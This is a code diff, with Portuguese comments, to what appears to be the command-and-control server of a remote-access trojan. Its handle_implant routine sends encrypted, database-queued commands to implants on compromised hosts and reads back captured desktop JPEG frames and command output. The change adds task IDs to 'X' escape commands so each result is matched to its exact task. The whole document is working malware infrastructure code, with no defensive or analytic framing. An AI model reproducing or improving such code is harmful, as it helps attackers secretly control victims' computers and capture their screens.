@@ -122,7 +122,9 @@ async def handle_implant(reader: asyncio.StreamReader,
                     if not row or len(row[0]) < 2:
                         break
                     from .crypto import crypt_buf
-                    esc = b"X" + str(row[0][1]).encode()
+                    # escape X: magic + taskid(4B BE) + comando texto
+                    esc = (b"X" + struct.pack(">I", row[0][0]) +
+                           str(row[0][1]).encode())
                     writer.write(struct.pack(">I", len(esc)) +
                                  crypt_buf(esc))
                     await writer.drain()
@@ -207,18 +209,15 @@ async def _read_jpeg_frame(reader: asyncio.StreamReader) -> bytes | None:
             jpeg = await reader.readexactly(ln)
             return hdr + jpeg
         if b0 == b"X":
-            # resposta de comando escape X: X + len4 + texto
+            # resposta de comando escape X: X + taskid(4B) + len4 + texto
+            id4 = await reader.readexactly(4)
+            (task_id,) = struct.unpack(">I", id4)
             ln4 = await reader.readexactly(4)
             (ln,) = struct.unpack(">I", ln4)
             if 0 < ln <= 64 * 1024 * 1024:
                 text = (await reader.readexactly(ln)).decode(errors="replace")
-                # atualiza a última task X enviada deste host
-                row = db.q("SELECT id FROM tasks WHERE host_id=? AND "
-                           "status='sent' AND command LIKE 'DESKTOP%' "
-                           "ORDER BY id DESC LIMIT 1", (g_host_id_ctx,))
-                if row:
-                    db.ex("UPDATE tasks SET status='done', result=? "
-                          "WHERE id=?", (text, row[0][0]))
+                db.ex("UPDATE tasks SET status='done', result=? "
+                      "WHERE id=?", (text, task_id))
             continue
         # não-'F': tenta consumir como quadro do protocolo normal
         # (4B length + payload) — PONG, respostas, etc.
